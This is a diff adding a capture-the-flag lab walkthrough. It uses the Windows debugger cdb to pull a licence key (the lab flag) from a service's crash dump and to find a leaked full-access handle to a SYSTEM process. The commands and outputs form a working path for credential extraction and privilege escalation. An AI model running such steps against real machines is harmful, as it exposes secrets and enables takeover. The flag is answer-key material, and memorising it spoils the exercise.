@@ -1,0 +1,24 @@
+Run on TBL-JUMP-01. Debugging Tools for Windows (cdb.exe) ships on the box.
+The contractor left both PDBs cached under C:\symCache, so symbols resolve offline.
+
+set CDB=C:\Program Files\Windows Kits\10\Debuggers\x64\cdb.exe
+set DUMP=C:\ProgramData\Timberline Systems\Device Health\crashdumps\svchost.exe.4392.dmp
+set SYM=srv*C:\symCache
+
+# 1. Map the service DLL and dump its custom functions
+"%CDB%" -z "%DUMP%" -y "%SYM%" -i "%SYM%" -c ".reload /f; lm m timberline*; x timberlinehealthcore!*; q"
+#    -> LoadAgentConfig, IsDebugLoggingEnabled, EnableDebugLogging, ResolveExtDllPath,
+#       LaunchTrayAsUser, GatherSessionAssetInfo, plus imports CreateProcessAsUserW,
+#       WTSQueryUserToken, CreateEnvironmentBlock.
+
+# 2. User flag. LoadAgentConfig reads LicenceKey= from the locked config\agent.conf
+#    and stores it in the process environment as TDHA_LICENCE_KEY. The stack copies
+#    are wiped with RtlSecureZeroMemory, the environment copy is not, and the full
+#    memory dump preserves it.
+"%CDB%" -z "%DUMP%" -y "%SYM%" -i "%SYM%" -c "!peb; q"
+#    -> TDHA_LICENCE_KEY=THM{cr4sh_dump5_n3v3r_f0rg3t}
+
+# 3. Confirm the leaked handle in the live support-mode tray (PID varies per run).
+#    Non-invasive attach, enumerate handles, detach without killing the process.
+"%CDB%" -pv -p <TRAY_PID> -c "!handle 0 f Process; !handle 0 f Thread; !handle 0 f Token; qd"
+#    -> Process handle, GrantedAccess 0x1fffff, Process Id 2356 (the SYSTEM service)
